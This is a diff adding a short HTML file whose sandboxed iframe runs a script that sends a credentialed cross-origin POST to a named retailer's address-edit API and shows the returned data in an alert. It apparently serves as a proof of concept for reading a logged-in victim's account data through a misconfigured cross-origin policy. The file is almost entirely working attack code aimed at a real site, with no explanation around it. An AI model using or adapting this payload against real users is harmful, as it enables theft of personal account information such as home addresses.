@@ -1,0 +1,10 @@
+<iframe 
+  sandbox="allow-scripts allow-forms allow-same-origin" 
+  srcdoc="<script>
+    var xhr = new XMLHttpRequest();
+    xhr.open('POST', 'https://www.temu.com/br/api/bg-origenes/address/edit/page/config/', true);
+    xhr.withCredentials = true;
+    xhr.onload = function() { alert('Data: ' + xhr.responseText); };
+    xhr.send();
+  </script>">
+</iframe>
